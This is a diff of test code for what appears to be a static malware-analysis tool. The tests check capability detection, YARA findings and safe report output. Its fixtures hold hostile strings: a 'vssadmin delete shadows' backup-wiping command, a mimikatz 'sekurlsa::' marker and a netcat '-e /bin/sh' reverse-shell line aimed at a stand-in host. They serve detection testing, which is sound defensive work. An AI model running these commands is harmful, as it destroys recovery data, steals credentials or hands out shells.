@@ -167,6 +167,7 @@ def test_json_report():
             "signature": None,
         },
         "elf": None,
+        "capabilities": [],
         "indicators": [],
         "strings": None,
         "findings": [
@@ -209,6 +210,7 @@ def test_the_text_about_a_program():
         ("imphash", "44ed884266b1fdfcbd984a229a79fbd1"),
         ("overlay", "69 bytes behind the program, from byte 2,048: PDF document, entropy 4.81"),
         ("signature", "none"),
+        ("can", "connect to another computer: connect (T1095)"),
     ]
 
 
@@ -397,6 +399,56 @@ def test_names_in_a_linux_program_cannot_change_the_report():
     normal = rows("a", elf(imports=["a"], exports=["b"]))
     assert text.count("\n") == 1 + len(normal) + 1 - 1
     assert as_json(examine("a", "a", data))[:-1].isprintable()
+
+
+def test_the_text_about_capabilities():
+    imports = {"KERNEL32.dll": ["FindNextFileW"], "ADVAPI32.dll": ["CryptEncrypt"]}
+    # A function that is loaded later counts too.
+    data = windows_program([("a", "r-x", RETURN)], imports=imports, delayed={"b.dll": ["WinExec"]})
+    encrypt = "go through folders and encrypt data: FindNextFileW, CryptEncrypt (T1486)"
+    assert [row for row in rows("a", data) if row[0] == "can"] == [
+        ("can", "start other programs: WinExec (T1106)"),
+        ("can", encrypt),
+    ]
+    # In a Linux program, only what it needs counts, and not what it offers to others.
+    data = elf(imports=["ptrace"], exports=["execve"])
+    assert [row for row in rows("a", data) if row[0] == "can"] == [
+        ("can", "read and change another process: ptrace (T1055.008)")
+    ]
+
+
+def test_json_about_capabilities():
+    names = ["execve", "execv", "execvp", "execvpe", "execl", "execlp", "execle", "fexecve"]
+    report = examine("a", "a", elf(imports=[*names, "posix_spawn"]))
+    assert json.loads(as_json(report))["capabilities"] == [
+        {
+            "action": "start other programs",
+            "technique": "T1106",
+            "functions": [*names, "posix_spawn"],
+        }
+    ]
+    assert "fexecve and 1 more (T1106)" in as_text(report)
+
+
+def test_the_yara_rules_are_for_every_file():
+    text = rows("a.bat", b"vssadmin delete shadows /all")[-1]
+    evidence = 'commands that delete the backups of Windows: "delete shadows /" at 0x9 (T1490)'
+    assert text == ("delete_backups", evidence)
+    program = examine("a", "a", pe(tables={4: (1, 1)}) + b"sekurlsa::")
+    assert [found.rule for found in program.findings] == ["bad_signature", "dump_passwords"]
+
+
+def test_the_text_that_a_rule_finds_cannot_change_the_report():
+    data = b"nc \x1b[2J http://a.example -e /bin/sh"
+    text = as_text(examine("a", "a", data))
+    assert r'"nc \x1b[2J hxxp[://]a[.]example -e /bin/sh" at 0x0' in text
+    assert "\x1b" not in text
+
+
+def test_a_search_with_the_rules_that_does_not_end_is_a_problem(monkeypatch):
+    problem = "the search with the YARA rules did not finish: timeout"
+    monkeypatch.setattr("peek.report.find_rules", lambda _: ([], [problem]))
+    assert rows("a", b"abc")[-1] == ("problem", problem)
 
 
 def test_the_text_about_indicators():
